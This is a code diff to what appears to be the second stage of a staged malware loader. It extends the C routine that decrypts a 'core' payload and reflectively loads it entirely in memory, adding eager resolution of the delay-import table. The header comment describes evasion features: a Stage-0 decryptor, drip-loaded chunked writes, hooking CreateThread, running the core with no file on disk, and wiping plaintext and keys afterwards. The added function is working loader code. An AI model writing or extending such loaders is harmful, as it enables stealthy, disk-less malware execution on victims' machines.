@@ -7,9 +7,10 @@
  *      by Stage-0 (BCrypt function pointers come from api).
  *   2. Reflective-loads the decrypted PE core entirely in memory: maps
  *      headers/sections (Drip Loading chunked writes), applies base
- *      relocations, resolves the import table (loading system DLLs and
- *      preserving GetProcAddress semantics), hooks CreateThread for per-thread
- *      static TLS, registers the runtime function table, initializes TLS and
+ *      relocations, resolves the import table and eager delay-import table
+ *      (loading system DLLs and preserving GetProcAddress semantics), hooks
+ *      CreateThread for per-thread static TLS, registers the runtime function
+ *      table, initializes TLS and
  *      invokes TLS callbacks, applies W^X section protections, and calls the
  *      core entry point in-process. No temporary executable is written to disk.
  *   3. Wipes decrypted plaintext and key material before returning; on error
@@ -349,6 +350,71 @@ static int cs_resolve_imports(unsigned char *base, const ghost_image_t *img) {
     return 1;
 }
 
+/* Eagerly resolves IMAGE_DIRECTORY_ENTRY_DELAY_IMPORT (RVA-based descriptors)
+ * and fills each delay IAT slot so the core never needs __delayLoadHelper2. */
+static int cs_resolve_delay_imports(unsigned char *base, const ghost_image_t *img) {
+    if (img->num_dir <= IMAGE_DIRECTORY_ENTRY_DELAY_IMPORT) return 1;
+    ULONG dir_rva = img->dir_rva[IMAGE_DIRECTORY_ENTRY_DELAY_IMPORT];
+    ULONG dir_size = img->dir_size[IMAGE_DIRECTORY_ENTRY_DELAY_IMPORT];
+    if (dir_rva == 0 || dir_size == 0) return 1;
+    if (!cs_section_bounds(img, dir_rva, dir_size)) return 0;
+    if (dir_size < 32) return 0;
+    ULONG count = dir_size / 32;
+    for (ULONG i = 0; i < count; i++) {
+        const unsigned char *desc = base + dir_rva + i * 32;
+        ULONG attrs = cs_rd32(desc);
+        ULONG name_rva = cs_rd32(desc + 4);
+        ULONG hmod_rva = cs_rd32(desc + 8);
+        ULONG iat_rva = cs_rd32(desc + 12);
+        ULONG int_rva = cs_rd32(desc + 16);
+        if (attrs == 0 && name_rva == 0 && hmod_rva == 0 && iat_rva == 0 && int_rva == 0) break;
+        if ((attrs & 1u) == 0) return 0; /* only dlattrRva descriptors supported */
+        if (name_rva == 0 || iat_rva == 0 || int_rva == 0) return 0;
+        if (name_rva >= img->size_of_image) return 0;
+        const char *dll = (const char *)(base + name_rva);
+        ULONG max_name = img->size_of_image - name_rva;
+        ULONG nlen = 0;
+        while (nlen < max_name && dll[nlen]) nlen++;
+        if (nlen == 0 || nlen >= 260) return 0;
+        HMODULE mod = g_api->LoadLibraryA(dll);
+        if (!mod) return 0;
+        if (hmod_rva != 0) {
+            if (!cs_section_bounds(img, hmod_rva, sizeof(void *))) return 0;
+            *(uint64_t *)(base + hmod_rva) = (uint64_t)(uintptr_t)mod;
+        }
+        for (ULONG j = 0; j < 8192; j++) {
+            if (!cs_section_bounds(img, int_rva, (j + 1) * 8) ||
+                !cs_section_bounds(img, iat_rva, (j + 1) * 8)) return 0;
+            uint64_t ent = cs_rd64(base + int_rva + j * 8);
+            if (ent == 0) break;
+            FARPROC proc = NULL;
+            const char *import_name = NULL;
+            if (ent & (1ULL << 63)) {
+                proc = g_api->GetProcAddress(mod, (LPCSTR)(uintptr_t)(ent & 0xffff));
+            } else {
+                if (ent > 0xffffffffULL) return 0;
+                ULONG nr = (ULONG)ent;
+                if (nr >= img->size_of_image || img->size_of_image - nr < 3) return 0;
+                const char *nm = (const char *)(base + nr + 2);
+                ULONG rem = img->size_of_image - nr - 2;
+                ULONG nl = 0;
+                while (nl < rem && nm[nl]) nl++;
+                if (nl == 0 || nl >= 512) return 0;
+                proc = g_api->GetProcAddress(mod, nm);
+                import_name = nm;
+            }
+            if (!proc) return 0;
+            uint64_t *slot = (uint64_t *)(base + iat_rva + j * 8);
+            *slot = (uint64_t)(uintptr_t)proc;
+            if (import_name && cs_streq(import_name, "CreateThread") && g_api->CreateThread &&
+                g_hook_count < CS_MAX_IMPORT_SLOTS) {
+                g_hook_slots[g_hook_count++] = slot;
+            }
+        }
+    }
+    return 1;
+}
+
 static void cs_apply_hooks(void) {
     for (ULONG i = 0; i < g_hook_count; i++) {
         if (g_hook_slots[i]) {
@@ -595,6 +661,7 @@ __declspec(dllexport) int stage1_entry(const ghost_stage1_api_t *api, const ghos
     uint64_t delta = (uint64_t)(uintptr_t)base - img.preferred_base;
     if (!cs_apply_relocations(base, img.size_of_image, &img, delta)) goto cleanup;
     if (!cs_resolve_imports(base, &img)) goto cleanup;
+    if (!cs_resolve_delay_imports(base, &img)) goto cleanup;
     cs_apply_hooks();
     if (!cs_setup_image_tls(base, &img)) goto cleanup;
     cs_register_exceptions(base, &img);
